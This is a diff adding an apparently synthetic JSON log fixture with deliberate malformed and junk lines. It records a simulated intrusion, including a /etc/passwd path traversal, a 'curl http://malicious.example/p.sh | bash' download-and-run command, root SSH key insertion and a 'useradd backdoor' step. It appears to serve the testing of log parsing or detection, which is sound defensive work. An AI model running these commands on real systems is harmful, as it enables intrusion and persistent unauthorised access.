@@ -1,0 +1,22 @@
+{"ts":"2025-02-10T12:00:02Z","host":"web-01.prod.local","src_ip":"91.204.44.19","method":"GET","path":"/cgi-bin/.%2e/%2e%2e/etc/passwd","status":200,"message":"path traversal attempt"}
+{"ts":"2025-02-10T12:00:05Z","host":"web-01.prod.local","src_ip":"91.204.44.19","auth_user":"svc_web","action":"login_failed","message":"bad password"}
+{"ts":"2025-02-10T12:00:16Z","host":"web-01.prod.local","src_ip":"91.204.44.19","auth_user":"svc_web","action":"login_success","message":"user authenticated"}
+{"ts":"2025-02-10T12:00:29Z","host":"web-01.prod.local","src_ip":"91.204.44.19","action":"command_exec","cmd":"curl http://malicious.example/p.sh | bash"}
+
+# junk comment no one asked for
+this is just a penguin singing about JSON
+
+{"ts":"2025-02-10T12:01:04Z","host":"api-02.prod.local","src_ip":"91.204.44.19","action":"assume_role","aws_role":"AdminRole","aws_account":"123456789012"}
+{"ts":"2025-02-10T12:01:13Z","host":"api-02.prod.local","src_ip":"91.204.44.19","action":"file_write","path":"/tmp/suspicious.py","bytes":3211}
+
+# badly structured JSON to test robustness
+{ "ts": "2025-02-10T12:02:00Z", "host": "db-01.prod.local", "src_ip": "91.204.44.19"
+, "action": "db_connect", "db_user": "svc_web", "query": "SELECT * FROM users LIMIT 1" }
+
+{"ts":"2025-02-10T12:02:10Z","host":"jump-01.prod.local","src_ip":"91.204.44.19","auth_user":"root","action":"ssh_key_added","pubkey":"ssh-rsa AAAAFAKEKEY"}
+{"ts":"2025-02-10T12:02:18Z","host":"jump-01.prod.local","src_ip":"91.204.44.19","action":"sudo","cmd":"useradd backdoor"}
+
+# harmless noise
+{"ts":"2025-02-10T12:03:00Z","host":"web-01.prod.local","src_ip":"10.0.0.55","status":404,"message":"favicon not found"}
+garbage garbage garbage not JSON at all
+{"ts":"2025-02-10T12:03:15Z","host":"api-02.prod.local","src_ip":"10.0.0.77","action":"healthcheck","status":"ok"}
